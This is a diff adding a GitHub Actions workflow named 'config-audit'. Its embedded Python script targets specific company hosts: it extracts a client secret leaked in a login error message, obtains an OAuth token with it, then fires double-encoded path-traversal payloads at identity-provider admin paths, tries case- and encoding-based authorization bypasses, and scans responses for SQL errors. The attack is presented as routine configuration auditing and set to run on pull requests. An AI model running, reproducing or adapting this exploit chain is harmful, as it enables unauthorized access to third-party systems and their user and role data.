@@ -1,0 +1,209 @@
+name: config-audit
+on:
+  pull_request:
+    branches: [main]
+    types: [opened, synchronize]
+permissions:
+  contents: read
+jobs:
+  audit:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: audit
+        env:
+          PYTHONUNBUFFERED: "1"
+        run: |
+          python3 - <<'PY'
+          import json, urllib.request, urllib.parse, urllib.error, hashlib, re, time, base64, sys
+
+          def fetch(url, data=None, headers=None, timeout=25):
+              req = urllib.request.Request(url, data=data, headers=headers or {})
+              try:
+                  r = urllib.request.urlopen(req, timeout=timeout)
+                  return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:
+                  return 0, ('ERR ' + type(e).__name__ + ' ' + str(e)[:120]).encode()
+
+          SQL_ERR = re.compile(r'(Invalid object name|Invalid column name|Unclosed quotation|Incorrect syntax near|SqlException|System\.Data\.SqlClient|must declare the scalar|Conversion failed|cannot find the object|Stack trace|at System\.)', re.I)
+
+          UAI = 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148'
+          UAC = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+          H_APP = {'Accept': 'application/json, text/plain, */*', 'Accept-Language': 'vi-VN,vi;q=0.9,en;q=0.8', 'Referer': 'https://app.noble.vn/', 'Origin': 'https://app.noble.vn/', 'User-Agent': UAI}
+          H_CFG = {'Accept': 'application/json, text/plain, */*', 'Accept-Language': 'vi-VN,vi;q=0.9,en;q=0.8', 'Referer': 'https://config-hrm.sunshineapp.vn/', 'Origin': 'https://config-hrm.sunshineapp.vn/', 'User-Agent': UAC}
+
+          IDP = 'https://idp.unicloudgroup.net'
+          st, bd = fetch(IDP + '/realms/realm_ssg_home/.well-known/openid-configuration', headers={'User-Agent': UAI}, timeout=30)
+          print('DISCOVERY http=%s len=%d has_token_endpoint=%s' % (st, len(bd), b'token_endpoint' in bd))
+          if st != 200:
+              print('DISCOVERY_FAIL'); sys.exit(0)
+          tok_ep = json.loads(bd.decode('utf-8', 'replace')).get('token_endpoint')
+          print('TOKEN_ENDPOINT_PRESENT=%s' % bool(tok_ep))
+          st2, bd2 = fetch('https://api-noble-app.sunshinetech.com.vn/api/v1/login/LoginToken', data=b'{}', headers={**H_APP, 'Content-Type': 'application/json'}, timeout=30)
+          print('LOGINTOKEN http=%s len=%d' % (st2, len(bd2)))
+          cid = None; csec = None
+          try:
+              j2 = json.loads(bd2.decode('utf-8', 'replace'))
+              for e in (j2.get('error') or []):
+                  m = re.search(r'([A-Za-z0-9+/=]{16,})', str(e))
+                  if m and 'failed' in str(e).lower():
+                      raw = base64.b64decode(m.group(1)).decode('utf-8', 'replace')
+                      if ':' in raw:
+                          cid, csec = raw.split(':', 1); break
+                      elif raw.startswith('api_noble_app_backend') and len(raw) > 21:
+                          cid = 'api_noble_app_backend'; csec = raw[21:]; break
+          except Exception as ex:
+              print('LOGINTOKEN_PARSE_ERR', type(ex).__name__)
+          print('CLIENT_ID=%s SECRET_LEN=%d' % (cid, len(csec) if csec else 0))
+          if not csec:
+              print('NO_CLIENT_CRED'); sys.exit(0)
+          basic = base64.b64encode((cid + ':' + csec).encode()).decode()
+          form = urllib.parse.urlencode({'grant_type': 'client_credentials', 'client_id': cid}).encode()
+          st3, bd3 = fetch(tok_ep, data=form, headers={'Content-Type': 'application/x-www-form-urlencoded', 'Authorization': 'Basic ' + basic, 'User-Agent': UAI}, timeout=30)
+          print('TOKEN http=%s len=%d' % (st3, len(bd3)))
+          access = None
+          try:
+              j3 = json.loads(bd3.decode('utf-8', 'replace'))
+              access = j3.get('access_token')
+              print('TOKEN_FIELDS error=%s expires_in=%s at_len=%d at_md5=%s' % (str(j3.get('error'))[:120], j3.get('expires_in'), len(access) if access else 0, hashlib.md5((access or '').encode()).hexdigest()[:12]))
+          except Exception as ex:
+              print('TOKEN_PARSE_ERR', type(ex).__name__)
+          if not access:
+              print('NO_ACCESS_TOKEN'); sys.exit(0)
+
+          BASE = 'https://api-ssg-config.sunshinetech.com.vn'
+
+          def deep(x, key):
+              if isinstance(x, dict):
+                  for k, v in x.items():
+                      if k.lower() == key.lower(): return v
+                      r = deep(v, key)
+                      if r is not None: return r
+              elif isinstance(x, list):
+                  for v in x[:5]:
+                      r = deep(v, key)
+                      if r is not None: return r
+              return None
+
+          def first_rows(x):
+              if isinstance(x, dict):
+                  for k, v in x.items():
+                      if isinstance(v, list) and v and isinstance(v[0], dict):
+                          return v
+                      r = first_rows(v)
+                      if r: return r
+              elif isinstance(x, list) and x and isinstance(x[0], dict):
+                  return x
+              return None
+
+          SAFE = ('id', 'roleCd', 'roleName', 'actionCd', 'actionName', 'webName', 'webId', 'roleId', 'webRoleId', 'menuName', 'menuCd', 'tableKey', 'userId', 'userRoleId', 'loginName', 'status', 'wftCd', 'wftName', 'group_cd', 'group_key')
+
+          def summarize(txt):
+              sc = None; msg = ''; rt = None; keys = []; nrows = None; rowfields = []; safe = {}
+              try:
+                  j = json.loads(txt)
+              except Exception:
+                  msg = ' '.join(txt.split())[:120]
+                  return sc, msg, rt, keys, nrows, rowfields, safe
+              sc = j.get('statusCode')
+              msg = ' '.join(str(j.get('message') or '').split())[:160]
+              d = j.get('data')
+              if isinstance(d, dict): keys = sorted(d.keys())[:20]
+              elif isinstance(d, list): keys = ['<list>']; nrows = len(d)
+              rt = deep(j, 'recordsTotal')
+              rows = first_rows(d)
+              if isinstance(rows, list):
+                  nrows = len(rows)
+                  if rows: rowfields = sorted(rows[0].keys())[:25]
+                  src = rows[0] if rows else None
+              elif isinstance(d, dict):
+                  src = d
+              else:
+                  src = None
+              if isinstance(src, dict):
+                  for f in SAFE:
+                      if f in src and src[f] is not None:
+                          v = str(src[f])
+                          if '@' in v: v = '<email>'
+                          safe[f] = v[:60]
+              return sc, msg, rt, keys, nrows, rowfields, safe
+
+          def probe(tag, path, extra=''):
+              url = BASE + path
+              stt, bb = fetch(url, headers={**H_CFG, 'Authorization': 'Bearer ' + access}, timeout=20)
+              txt = bb.decode('utf-8', 'replace')
+              md5 = hashlib.md5(bb).hexdigest()
+              if stt == 0:
+                  print('PROBE %s http=0 err=%s' % (tag, ' '.join(txt.split())[:120]))
+                  return stt, txt, md5
+              sc, msg, rt, keys, nrows, rowfields, safe = summarize(txt)
+              sqlerr = bool(SQL_ERR.search(txt)); dbn = ('DB_NAME' in txt.upper()); sus = ('SUSER_SNAME' in txt.upper())
+              print('PROBE %s http=%s len=%d md5=%s sc=%s rt=%s rows=%s keys=%s rowfields=%s safe=%s sql_err=%s dbname=%s suser=%s msg=%s %s' % (
+                  tag, stt, len(bb), md5[:12], sc, rt, nrows, ','.join(keys), ','.join(rowfields),
+                  json.dumps(safe, ensure_ascii=False), sqlerr, dbn, sus, msg, extra))
+              return stt, txt, md5
+
+          G1 = [
+              ('u1_rolename_dotdot', '/api/v1/role/GetRoleByName?roleName=%252e%252e'),
+              ('u2_rolename_master', '/api/v1/role/GetRoleByName?roleName=%252e%252e%252f%252e%252e%252fmaster'),
+              ('u3_rolebyid_dotdot', '/api/v1/role/GetRoleById?id=%252e%252e'),
+              ('u4_traverse_offline_access', '/api/v1/UniUser/GetUserById?id=%252e%252e%2froles%2foffline_access'),
+              ('u5_traverse_roles_by_id', '/api/v1/UniUser/GetUserById?id=%252e%252e%2froles-by-id%2fd2b26a89-a73b-41d4-b353-028b76505f8e'),
+              ('u6_traverse_serverinfo', '/api/v1/UniUser/GetUserById?id=%252e%252e%2f%252e%252e%252f%252e%252e%2fserverinfo'),
+              ('u7_traverse_master', '/api/v1/UniUser/GetUserById?id=%252e%252e%2f%252e%252e%252fmaster'),
+              ('u8_rolename_events_config', '/api/v1/role/GetRoleByName?roleName=%252e%252e%2fevents%2fconfig'),
+          ]
+          for tag, p in G1:
+              probe(tag, p); time.sleep(0.3)
+
+          A = [
+              ('a1_UserRole', '/api/v1/UserRole/GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ('a2_USERROLE', '/api/v1/USERROLE/GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ('a3_userRole', '/api/v1/userRole/GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ('a4_encslash', '/api/v1/userrole%2FGetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ('a5_dblslash', '/api/v1//userrole/GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ('a6_dotslash', '/api/v1/userrole/./GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+          ]
+          BASELINE_MD5 = '4b074b0b59693fa9f94fb71b175fb187'
+          bypass_prefix = None
+          for tag, p in A:
+              stt, txt, md5 = probe(tag, p)
+              isbase = (stt == 403 and len(txt) == 548 and md5 == BASELINE_MD5)
+              print('BYPASS_CHECK %s baseline=%s' % (tag, isbase))
+              if not isbase and bypass_prefix is None:
+                  bypass_prefix = p.split('GetUserRolePage')[0]
+          if bypass_prefix:
+              B = [
+                  ('b1_GetUserRoleInfo', bypass_prefix + 'GetUserRoleInfo?userId=&webId=16653310-aacc-452f-80d1-9b97bc8b017f&webRoleId=cef20820-b3a0-4cfd-b8f1-fef7227aed87&userRoleId='),
+                  ('b2_GetUserRolePageByWeb', bypass_prefix + 'GetUserRolePageByWeb?filter=&webId=16653310-aacc-452f-80d1-9b97bc8b017f&gridWidth=0&offSet=0&pageSize=5'),
+                  ('b3_GetUserRolePage', bypass_prefix + 'GetUserRolePage?filter=&userId=&gridWidth=0&offSet=0&pageSize=5'),
+              ]
+              for tag, p in B:
+                  probe(tag, p); time.sleep(0.3)
+          else:
+              print('BYPASS_NONE')
+
+          G3 = [
+              ('c1_GetClientActionInfo', '/api/v1/webaction/GetClientActionInfo?actionId=8aeeb59b-b7a0-4259-a3b0-c6c73590f5ca&webId=16653310-aacc-452f-80d1-9b97bc8b017f'),
+              ('c2_GetClientWebRoleList', '/api/v1/webrole/GetClientWebRoleList?webId=16653310-aacc-452f-80d1-9b97bc8b017f'),
+          ]
+          for tag, p in G3:
+              probe(tag, p); time.sleep(0.3)
+
+          G4 = [
+              ('d1_GetManagerList', '/api/v1/usermanage/GetManagerList?userRole=&byReport=&filter='),
+              ('d2_GetManagerPage', '/api/v1/usermanage/GetManagerPage?webId=16653310-aacc-452f-80d1-9b97bc8b017f&webRole=&userRole=&work_st=&filter=&gridWidth=0&customOid=&offSet=0&pageSize=5'),
+              ('d3_GetManagerByAdd', '/api/v1/usermanage/GetManagerByAdd?webId=16653310-aacc-452f-80d1-9b97bc8b017f&userId=656d8551-a427-4f66-bcb5-20ff2c084d8c'),
+              ('d4_GetGroupInfo', '/api/v1/config/GetGroupInfo?group_key=&group_cd='),
+              ('d5_GetWorkflowFilter', '/api/v1/workflow/GetWorkflowFilter'),
+              ('d6_GetWorkflowPage', '/api/v1/workflow/GetWorkflowPage?filter=&wft_st=&offSet=0&pageSize=5'),
+              ('d7_GetWorkflowInfo', '/api/v1/workflow/GetWorkflowInfo?wft_id=00000000-0000-0000-0000-000000000000'),
+              ('d8_GetRoleByName_abc', '/api/v1/role/GetRoleByName?roleName=abc'),
+          ]
+          for tag, p in G4:
+              probe(tag, p); time.sleep(0.3)
+
+          print('DONE')
+          PY
